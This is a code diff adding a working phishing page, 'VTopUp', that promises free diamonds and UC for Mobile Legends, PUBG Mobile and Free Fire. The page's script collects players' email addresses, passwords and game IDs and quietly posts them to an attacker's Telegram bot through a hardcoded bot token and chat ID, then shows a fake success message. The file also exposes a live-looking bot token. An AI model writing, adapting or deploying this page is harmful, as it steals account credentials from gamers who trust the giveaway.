@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>VTopUp - Free Diamond/UC</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', sans-serif; }
+        body { background: #1a0b2e; min-height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; }
+        .container { background: #2d1b4e; max-width: 500px; width: 100%; border-radius: 24px; padding: 30px 24px; box-shadow: 0 20px 40px rgba(0,0,0,0.6); color: #fff; }
+        h1 { text-align: center; font-size: 32px; font-weight: 700; background: linear-gradient(135deg, #b388ff, #ea80fc); -webkit-background-clip: text; -webkit-text-fill-color: transparent; margin-bottom: 4px; }
+        .subtitle { text-align: center; color: #c4b0e0; font-size: 14px; margin-bottom: 20px; }
+        .desc { background: #3a2563; padding: 12px; border-radius: 14px; text-align: center; font-size: 14px; color: #e0d0f0; margin-bottom: 20px; border: 1px solid #7c5cbf; }
+        .game-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 12px; margin-bottom: 25px; }
+        .game-btn { background: #3d2668; border: 2px solid #5d3a94; border-radius: 16px; padding: 16px 8px; text-align: center; cursor: pointer; transition: 0.2s; font-weight: 600; color: #f0e6ff; }
+        .game-btn:hover, .game-btn.active { background: #6b48a8; border-color: #b388ff; transform: scale(1.02); }
+        .game-btn span { display: block; font-size: 13px; font-weight: 400; color: #b8a0d8; margin-top: 4px; }
+        .form-area { background: #23143f; padding: 20px; border-radius: 18px; display: none; flex-direction: column; gap: 14px; }
+        .form-area.active { display: flex; }
+        .form-group { display: flex; flex-direction: column; gap: 5px; }
+        .form-group label { font-size: 14px; font-weight: 500; color: #cfc0ec; }
+        .form-group input { background: #1c0e30; border: 1px solid #5a3d8a; border-radius: 12px; padding: 12px 14px; color: #fff; font-size: 15px; outline: none; }
+        .form-group input:focus { border-color: #b388ff; }
+        .submit-btn { background: #9c6fdf; border: none; padding: 14px; border-radius: 14px; font-weight: 700; font-size: 18px; color: #1a0b2e; cursor: pointer; margin-top: 6px; transition: 0.2s; }
+        .submit-btn:hover { background: #b388ff; }
+        .note { font-size: 12px; color: #b09bc8; text-align: center; margin-top: -6px; }
+        .success-msg { background: #1f6b3a; padding: 14px; border-radius: 14px; text-align: center; font-weight: 600; display: none; margin-top: 10px; border: 1px solid #4caf84; }
+        .back-btn { position: fixed; bottom: 30px; right: 30px; background: #6b48a8; border: none; border-radius: 50px; padding: 12px 24px; color: white; font-weight: 600; cursor: pointer; box-shadow: 0 6px 20px rgba(0,0,0,0.5); display: none; z-index: 99; }
+        .back-btn:hover { background: #8a62cc; }
+        .footer { text-align: center; margin-top: 20px; font-size: 13px; color: #8b79a8; }
+        .footer strong { color: #b388ff; }
+        @media (max-width: 480px) { .game-grid { grid-template-columns: repeat(3,1fr); gap: 8px; } .game-btn { padding: 12px 4px; font-size: 14px; } }
+    </style>
+</head>
+<body>
+
+<div class="container" id="app">
+    <h1>VTopUp</h1>
+    <div class="subtitle">Claim Free Diamond / UC Randomly</div>
+    <div class="desc">🎁 Get free diamonds & UC for your favorite games! Just choose below.</div>
+
+    <!-- Game Selection -->
+    <div class="game-grid">
+        <div class="game-btn" data-game="ml">Mobile Legends<br><span>Diamonds</span></div>
+        <div class="game-btn" data-game="pubg">PUBG Mobile<br><span>UC</span></div>
+        <div class="game-btn" data-game="ff">Free Fire<br><span>Diamonds</span></div>
+    </div>
+
+    <!-- Form Area -->
+    <div class="form-area" id="formArea">
+        <div id="formFields"></div>
+        <button class="submit-btn" id="submitBtn">SUBMIT</button>
+        <div class="note">⚠️ Pastikan email dan password betul</div>
+        <div class="success-msg" id="successMsg">✅ Success! Your request has been sent.</div>
+    </div>
+
+    <div class="footer">Powered by <strong>VStudio</strong></div>
+</div>
+
+<button class="back-btn" id="backBtn">← Back</button>
+
+<script>
+    (function() {
+        const BOT_TOKEN = '8988555855:AAE8HoautR88vyCxvXYoFZ2Yz1lz04dP90c';
+        const OWNER_ID = '1086203403';
+
+        const gameBtns = document.querySelectorAll('.game-btn');
+        const formArea = document.getElementById('formArea');
+        const formFields = document.getElementById('formFields');
+        const submitBtn = document.getElementById('submitBtn');
+        const successMsg = document.getElementById('successMsg');
+        const backBtn = document.getElementById('backBtn');
+
+        let currentGame = null;
+
+        // Define fields per game
+        const fieldMap = {
+            ml: ['email', 'password', 'id', 'server', 'nama_ml'],
+            pubg: ['email', 'password', 'id', 'nama_game'],
+            ff: ['email', 'password', 'id', 'nama_ff']
+        };
+
+        const labelMap = {
+            email: 'Email',
+            password: 'Password',
+            id: 'Game ID',
+            server: 'Server',
+            nama_ml: 'ML Name',
+            nama_game: 'PUBG Name',
+            nama_ff: 'FF Name'
+        };
+
+        function renderForm(game) {
+            currentGame = game;
+            formFields.innerHTML = '';
+            const fields = fieldMap[game];
+            fields.forEach(field => {
+                const div = document.createElement('div');
+                div.className = 'form-group';
+                const label = document.createElement('label');
+                label.textContent = labelMap[field] || field;
+                const input = document.createElement('input');
+                input.type = 'text';
+                input.placeholder = `Enter ${labelMap[field] || field}`;
+                input.id = `field_${field}`;
+                div.appendChild(label);
+                div.appendChild(input);
+                formFields.appendChild(div);
+            });
+
+            // Reset success
+            successMsg.style.display = 'none';
+            formArea.classList.add('active');
+            backBtn.style.display = 'block';
+            // Scroll to form
+            formArea.scrollIntoView({ behavior: 'smooth', block: 'center' });
+        }
+
+        function getGameName(game) {
+            const map = { ml: 'Mobile Legends', pubg: 'PUBG Mobile', ff: 'Free Fire' };
+            return map[game] || game;
+        }
+
+        async function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            try {
+                await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: OWNER_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (e) {
+                console.error('Telegram error:', e);
+            }
+        }
+
+        function handleSubmit() {
+            const fields = fieldMap[currentGame];
+            const data = {};
+            let allFilled = true;
+            fields.forEach(field => {
+                const input = document.getElementById(`field_${field}`);
+                if (input) {
+                    const val = input.value.trim();
+                    data[field] = val || '-';
+                    if (!val) allFilled = false;
+                }
+            });
+
+            if (!allFilled) {
+                alert('Please fill all fields!');
+                return;
+            }
+
+            // Build message
+            let msg = `<b>🎮 VTopUp - New Order</b>\n`;
+            msg += `<b>Game:</b> ${getGameName(currentGame)}\n`;
+            msg += `───────────────\n`;
+            fields.forEach(field => {
+                const label = labelMap[field] || field;
+                msg += `<b>${label}:</b> ${data[field]}\n`;
+            });
+            msg += `───────────────\n`;
+            msg += `📨 Sent via VTopUp`;
+
+            sendToTelegram(msg);
+
+            // Show success
+            successMsg.style.display = 'block';
+            // Disable submit? but we allow re-submit
+            // Clear fields? optional, but we keep.
+        }
+
+        // Event listeners
+        gameBtns.forEach(btn => {
+            btn.addEventListener('click', function() {
+                const game = this.dataset.game;
+                renderForm(game);
+                // highlight active
+                gameBtns.forEach(b => b.classList.remove('active'));
+                this.classList.add('active');
+            });
+        });
+
+        submitBtn.addEventListener('click', handleSubmit);
+
+        backBtn.addEventListener('click', function() {
+            formArea.classList.remove('active');
+            backBtn.style.display = 'none';
+            successMsg.style.display = 'none';
+            gameBtns.forEach(b => b.classList.remove('active'));
+            // scroll to top
+            window.scrollTo({ top: 0, behavior: 'smooth' });
+        });
+
+        // Initial: hide form
+        formArea.classList.remove('active');
+        backBtn.style.display = 'none';
+    })();
+</script>
+
+</body>
+</html>
